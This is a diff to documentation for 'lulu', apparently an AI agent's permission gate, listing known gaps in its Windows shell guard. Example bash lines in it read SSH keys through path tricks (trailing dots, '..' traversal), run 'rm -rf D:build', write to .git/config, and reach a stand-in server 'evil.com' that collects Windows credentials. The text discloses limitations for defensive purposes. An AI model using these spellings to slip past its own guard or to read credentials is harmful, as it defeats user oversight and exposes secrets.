@@ -206,22 +206,19 @@ that sends the runner to `/tmp`, a share or another such place is asked about,
 and so is a justfile that names a file or folder from `/` or `\`, which `just`
 reads as Windows does.
 
-The shell guard misses some spellings. In a `bash` line, each of these can reach
-a place the gate protects and is judged safe:
+The gate judges a key or login as one in your profile folder, and in a second
+home too: the folder `HOMEDRIVE` and `HOMEPATH` name (a network `H:`), or
+`HOME`, when either differs from your profile as lulu starts.
 
-- a folder with a trailing `.` or space, which Windows drops for a native
-  program: `.lulu./config.yaml`, `.git./config`, `~/.ssh./id_rsa`
-- a folder named by its stream: `.lulu::$INDEX_ALLOCATION/x`
-- a path relative to another drive's current folder: `rm -rf D:build`
-- a second home folder on another drive (a network `HOMEDRIVE` such as `H:`):
-  `cat /h/.ssh/id_rsa` is not a read of a key
-- a path from the current folder of a drive, which is the workspace when it is
-  on that drive: `echo x > C:.git/config`, `echo x > C:.lulu/config.yaml`
-- a network share: `cat //evil.com/share/x` connects to the server with your
-  Windows credentials
+The gate has no finding for two kinds of `bash` line that reach past it:
 
-`auto` and `bypass` run these; `manual` asks, since none only reads inside the
-workspace.
+- a read of a network share: `cat //evil.com/share/x` connects to the server
+  with your Windows credentials
+- a read through a `..` that leads to a drive, of a name only Windows reads as
+  the protected one: `cat /tmp/../c/Users/me/.ssh./id_rsa` reads your key
+
+`manual` asks about each, since neither only reads inside the workspace; `auto`
+and `bypass` run them.
 
 ## Where keys live
 
